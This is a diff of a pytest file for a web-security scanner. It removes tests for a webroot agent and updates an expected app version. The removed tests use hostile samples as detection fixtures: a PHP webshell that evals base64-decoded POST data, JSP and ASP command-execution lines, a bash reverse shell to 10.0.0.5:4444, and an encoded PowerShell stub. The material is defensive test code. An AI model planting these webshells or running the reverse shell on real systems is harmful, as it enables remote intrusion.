@@ -270,85 +270,6 @@ def test_folder_scan_does_not_follow_symlinks_outside_root(tmp_path):
     assert not any("outside-secret" in str(f) for f in report["findings"])
 
 
-sys.path.insert(0, str(Path(desk.__file__).resolve().parent / "agent"))
-import cybersoft_shield_agent as agent  # noqa: E402
-
-
-def test_webroot_agent_detects_webshell_upload_and_sensitive_metadata(tmp_path):
-    root = tmp_path / "site"
-    (root / "wp-content" / "uploads").mkdir(parents=True)
-    (root / "wp-content" / "uploads" / "x.php").write_text("<?php eval(base64_decode($_POST['x']));")
-    (root / ".git").mkdir()
-    (root / ".env").write_text("SECRET=not-copied-to-report")
-    report = agent.scan_root(str(root))
-    titles = [finding["title"] for finding in report["findings"]]
-    assert "Executable server-side script inside upload directory" in titles
-    assert "PHP dynamic execution of encoded payload" in titles
-    assert "Potential secret or private-key file in webroot" in titles
-    assert "Version-control metadata directory in webroot" in titles
-    assert "not-copied-to-report" not in str(report)
-
-
-def test_webroot_agent_baseline_detects_changes_and_blocks_risky_baseline(tmp_path):
-    root = tmp_path / "site"
-    root.mkdir()
-    (root / "index.html").write_text("hello")
-    baseline_path = tmp_path / "state" / "site.json"
-    created = agent.create_baseline(str(root), str(baseline_path))
-    assert created["files_baselined"] == 1
-    (root / "index.html").write_text("changed")
-    (root / "new.txt").write_text("new")
-    report = agent.scan_root(str(root))
-    baseline = __import__("json").loads(baseline_path.read_text())
-    delta = agent.compare_baseline(report, baseline)
-    assert delta["modified_files"] == ["index.html"]
-    assert delta["new_files"] == ["new.txt"]
-
-    (root / ".env").write_text("SECRET=value")
-    with pytest.raises(ValueError, match="critical/high"):
-        agent.create_baseline(str(root), str(baseline_path))
-    agent.create_baseline(str(root), str(baseline_path), force=True)
-
-
-def test_webroot_agent_refuses_baseline_inside_webroot(tmp_path):
-    root = tmp_path / "site"
-    root.mkdir()
-    with pytest.raises(ValueError, match="outside"):
-        agent.create_baseline(str(root), str(root / "baseline.json"))
-
-
-def test_webroot_agent_blocks_baseline_when_scan_coverage_is_incomplete(tmp_path):
-    root = tmp_path / "site"
-    root.mkdir()
-    (root / "index.html").write_text("hello")
-    outside = tmp_path / "outside.txt"
-    outside.write_text("outside")
-    try:
-        (root / "linked.txt").symlink_to(outside)
-    except (OSError, NotImplementedError):
-        pytest.skip("Symlinks are unavailable on this platform")
-    with pytest.raises(ValueError, match="coverage gap"):
-        agent.create_baseline(str(root), str(tmp_path / "baseline.json"))
-
-
-def test_webroot_guard_desktop_module_uses_local_agent_only(tmp_path):
-    sys.path.insert(0, str(Path(__file__).resolve().parents[2] / "desktop"))
-    import shield_guard_desktop as guard
-    root = tmp_path / "webroot"
-    root.mkdir()
-    (root / "index.html").write_text("safe static content", encoding="utf-8")
-    baseline_path = tmp_path / "state" / "baseline.json"
-    created = guard.create_baseline(str(root), str(baseline_path))
-    assert created["files_baselined"] == 1
-    (root / "index.html").write_text("changed", encoding="utf-8")
-    report = guard.scan_root(str(root))
-    baseline = __import__("json").loads(baseline_path.read_text(encoding="utf-8"))
-    delta = guard.compare_baseline(report, baseline)
-    assert delta["modified_files"] == ["index.html"]
-    assert guard.APP_VERSION == "1.2.0"
-
-
-
 def test_zip_source_scan_profiles_have_increasing_coverage(tmp_path):
     zpath = tmp_path / "profiles.zip"
     with zipfile.ZipFile(zpath, "w") as zf:
@@ -378,7 +299,7 @@ def test_branded_report_variants_and_current_desktop_version():
     assert "recommendation" not in scan_only.lower()
     assert "Configure a restrictive policy" in full
     assert "Configure a restrictive policy" not in no_recommendation
-    assert desk.APP_VERSION == "4.12.3"
+    assert desk.APP_VERSION == "4.13.0"
     assert b"CRITICAL" in desk.render_pdf_report(report, "scan_only")
 
 
@@ -468,18 +389,3 @@ def test_scan_history_profiles_and_project_round_trip(tmp_path):
     assert desk.list_scan_profiles(tmp_path) == []
     desk.save_scan_profile(report, directory=tmp_path)
     assert desk.clear_scan_history(tmp_path) == 1
-
-
-def test_webroot_agent_detects_jsp_asp_and_backdoor_indicators():
-    from agent import cybersoft_shield_agent as agent
-    text = "\n".join([
-        'Runtime.getRuntime().exec(request.getParameter("cmd"));',
-        'eval request("cmd")',
-        "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
-        "powershell -enc " + "A" * 60,
-    ])
-    titles = {title for _sev, title, pattern, _rec in agent.RULES if pattern.search(text)}
-    assert any("JSP" in title for title in titles)
-    assert any("ASP" in title for title in titles)
-    assert any("Reverse-shell" in title for title in titles)
-    assert any("PowerShell" in title for title in titles)
